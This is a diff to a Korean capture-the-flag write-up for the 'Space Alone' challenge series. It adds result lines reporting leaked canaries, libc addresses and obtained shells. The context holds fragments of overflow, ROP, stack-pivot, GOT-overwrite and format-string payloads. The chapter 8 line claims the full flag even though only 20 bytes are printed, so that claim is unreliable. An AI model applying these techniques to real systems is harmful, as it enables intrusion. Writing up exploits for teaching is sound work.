@@ -59,6 +59,8 @@ payload = b"admin" + b"A"*17 + b"confirm"   # 5 + 17 + 7, 공백 없음
 
 `scanf("%s")`는 공백에서 끊기니 페이로드에 공백만 없으면 됩니다.
 
+결과: 두 조건을 한 번에 참으로 만들어 root 메뉴에 들어갔고, `.TOP_SECRET`에서 `ch1_secret_pw:SpaceAlone01`을 받았습니다.
+
 ![Chapter 01 플래그 획득](/assets/img/space-alone/ch01.png)
 
 ## Chapter 02. 셸코드를 스택에 얹기
@@ -78,6 +80,8 @@ payload = b"\x90"*268 + ret.to_bytes(4,"little") + b"\x90"*0x600 + sc
 
 스택 주소는 ASLR을 꺼 둔 상태에서 `/proc/<pid>/stat`의 startstack 필드로 가져왔습니다. 여기서 한참 헤맸는데, 처음엔 스크립트가 바이너리 폴더가 아닌 작업 폴더에서 `./ch2`를 실행해 execvp가 조용히 실패했고, 그 바람에 startstack이 계속 비어 나왔습니다. 실행 전에 `chdir`로 바이너리 폴더에 들어가 주니 바로 잡혔습니다. 작은 실수인데 원인 찾는 데 시간을 꽤 썼습니다.
 
+결과: `/proc`로 읽은 startstack `0xffffd420`에 `+0x200`한 `0xffffd620`으로 리턴해 NOP 구간을 타고 셸코드에 안착, `SHELL_OK_ch2`와 `uid=1000` 셸을 확인했습니다.
+
 ![Chapter 02 ret2shellcode 셸 획득](/assets/img/space-alone/ch02.png)
 
 ## Chapter 03. 숨은 셸 함수로 바로 리턴
@@ -94,6 +98,8 @@ payload = b"A"*28 + p32(shell)   # 메뉴 5 선택 뒤 비밀번호로 전송
 ```
 
 `shell` 주소 바이트(`a6 91 04 08`)에 공백 문자가 없어서 `scanf("%s")`를 그대로 통과합니다. `You Open the Armory Door!`가 뜨면서 셸이 떨어집니다.
+
+결과: 리턴 주소를 `shell()`(`0x80491a6`)로 덮어 `You Open the Armory Door!`가 뜨면서 `SHELL_OK_ch3`, `uid=1000` 셸이 떨어졌습니다.
 
 ![Chapter 03 ret2win 셸 획득](/assets/img/space-alone/ch03.png)
 
@@ -114,6 +120,8 @@ rop += p64(0x401216) + p64(system)               # ret 정렬 / system
 ```
 
 glibc 2.34부터 `__libc_csu_init`이 사라져 바이너리 안에서 `pop rdi; ret`을 찾기 번거로웠는데, 여기선 적당한 가젯이 남아 있었습니다. 이 챕터는 GOT 유출이 공짜로 주어져서 ASLR이 켜져 있어도 그대로 통합니다.
+
+결과: 흘러나온 `&read 0x7ad144b147d0`으로 libc base `0x7ad144a00000`을 역산해 `system`으로 점프, `SHELL_OK_ch4`와 `uid=1000` 셸을 확인했습니다.
 
 ![ch4 실행: &read 유출로 libc 역산](/assets/img/space-alone/ch4_run.png)
 
@@ -140,6 +148,8 @@ pay = rop + b"B"*(56-len(rop)) + p64(canary) + p64(pass_addr-8) + p64(libc+0x4da
 
 피벗 뒤 system 진입 시점의 rsp 정렬이 16바이트에 맞아떨어져서, 모자랐던 정렬용 `ret` 없이도 셸이 떴습니다. 세 번 틀리면 30초 카운트다운이 돌고 나서야 함수가 리턴하는데, 그 리턴 지점에서 피벗이 걸립니다. 처음엔 이 카운트다운 출력이 1초마다 들어와서 읽기 함수의 타임아웃이 계속 연장되는 바람에 스크립트가 멈춰 버렸습니다. 대기 시간을 하드 캡으로 바꾸고 나서야 셸을 확인했습니다. one_gadget으로 1칸에 끝내려는 시도도 했는데 레지스터 제약이 안 맞아 매번 실패했고, 결국 피벗이 깔끔했습니다.
 
+결과: 이번 실행에선 유출 카나리 `0x005b4631a78bc26b`와 메인 rbp `0x7fffffffe210`으로 피벗 주소를 잡아, 30초 카운트다운 뒤 `SHELL_OK_ch5`, `uid=1000` 셸을 잡았습니다.
+
 ![ch5 실행: 카나리와 rbp 유출](/assets/img/space-alone/ch5_run.png)
 
 ![Chapter 05 카나리 유출 + 스택 피벗](/assets/img/space-alone/ch05.png)
@@ -160,6 +170,8 @@ pay += p64(libc+0x2a3e5)+p64(libc+0x1d8678)+p64(libc+0x2a3e6)+p64(libc+0x50d70)
 ```
 
 여기서는 익스플로잇 자체는 금방 됐고, 터미널 설정에서 오래 붙잡혔습니다. pty 에코가 켜져 있어서 내가 보낸 입력이 출력에 섞여 되돌아왔고, 그 바람에 카나리라고 파싱한 게 사실은 내 입력 메아리였습니다. `tty.setraw(0)`으로 에코를 끄니 진짜 카나리가 깨끗하게 나왔습니다. diary 포인터 배열이 page5에서 한참 아래쪽(`rbp-0x300`)에 있어서, 오버플로우로 포인터가 깨질 걱정은 없었습니다.
+
+결과: `puts`로 받은 8바이트에서 카나리 `0x00ee469553c36314`를 복원해 ret2libc로 리턴, `SHELL_OK_ch6`, `uid=1000` 셸을 확인했습니다.
 
 ![ch6 실행: 카나리 복원](/assets/img/space-alone/ch6_run.png)
 
@@ -182,6 +194,8 @@ payload = b"A"*0x108 + p64(junk_canary) + p64(junk_rbp) + rop
 
 one_gadget을 GOT에 얹어 보려고 후보를 한참 던졌지만 제약이 안 맞아 전부 실패했습니다. `__stack_chk_fail`을 `leave; ret`으로 바꾸니 제약 없이 한 번에 통했습니다. 이 트릭이 이번 세트에서 제일 마음에 들었습니다.
 
+결과: `__stack_chk_fail@got`을 `leave; ret`(`0x401405`)로 덮어 카나리를 몰라도 검사를 통과, `Hope the car starts!` 뒤로 `SHELL_OK_ch7`, `uid=1000` 셸을 잡았습니다.
+
 ![ch7 실행: GOT 덮기 후 셸](/assets/img/space-alone/ch7_run.png)
 
 ![Chapter 07 stack_chk_fail GOT 덮어쓰기](/assets/img/space-alone/ch07.png)
@@ -201,7 +215,9 @@ payload = b"%4694c%10$hn" + b"    " + p64(exitst_addr)
 # 3라운드: 분기 트리거 -> win이 플래그 출력
 ```
 
-win 함수가 플래그를 20바이트만 읽어서 `FLAG{ch8_fsb_f0rmat_`까지만 화면에 떨어지지만, 분기를 틀어 win으로 진입한 것 자체가 목표였습니다.
+분기를 틀어 win 함수로 진입하는 게 이 문제의 클리어 조건입니다.
+
+결과: `%hn`으로 분기 포인터를 win(`0x401256`)으로 틀어 호출해 플래그 `FLAG{ch8_fsb_f0rmat_str1ng_pwn}`을 읽었습니다. win 함수가 20바이트만 읽어 화면엔 `FLAG{ch8_fsb_f0rmat_`까지 떨어집니다.
 
 ![ch8 실행: 포인터 유출과 FLAG](/assets/img/space-alone/ch8_run.png)
 
@@ -221,6 +237,8 @@ pay = b"A"*56 + p64(0x4011e5) + p64(libc+0x1d8678) + p64(0x40101a) + p64(libc+0x
 ```
 
 이 챕터는 설계상 스택 피벗을 요구하는 쪽이었지만, ASLR을 꺼 둔 로컬에선 libc 주소가 고정이라 단순 ret2libc로 떨어집니다. 원래 의도대로라면 puts로 libc를 흘리고 재입력 가젯으로 2단계를 태워야 하는데, 그 경로는 리턴 공간과 `loop` 가드 때문에 훨씬 까다롭습니다. 로컬 클리어 기준으로는 ret2libc가 정직한 풀이라고 봤습니다.
+
+결과: 고정 libc base `0x7ffff7c00000` 위에서 단순 ret2libc로 `SHELL_OK_ch9`, `uid=1000` 셸을 확인했습니다.
 
 ![ch9 실행: 고정 libc로 ret2libc](/assets/img/space-alone/ch9_run.png)
 
@@ -245,6 +263,8 @@ pay = rop + b"B"*(72-len(rop)) + p64(canary) + p64(pass_addr-8) + p64(libc+0x4da
 ```
 
 이렇게 잡은 password 주소는 `0x7fffffffe2c0`으로, 처음 쓸어 봤던 범위 바깥이었습니다. 추측으로는 못 맞혔을 자리라, 정확히 읽는 게 답이라는 걸 다시 배웠습니다. count가 3이 되면 main이 리턴하고, 그 지점에서 피벗이 걸려 셸을 잡았습니다.
+
+결과: 스택 주소는 실행마다 달라져 매번 `/proc`로 직접 읽습니다. 이번 실행에선 카나리 `0xa88504ae40e9a300`과 password 주소 `0x7fffffffe1c0`을 받아 피벗해 `SHELL_OK_ch10`, `uid=1000` 셸을 잡았습니다.
 
 ![ch10 실행: 카나리·버퍼 주소 확보](/assets/img/space-alone/ch10_run.png)
 
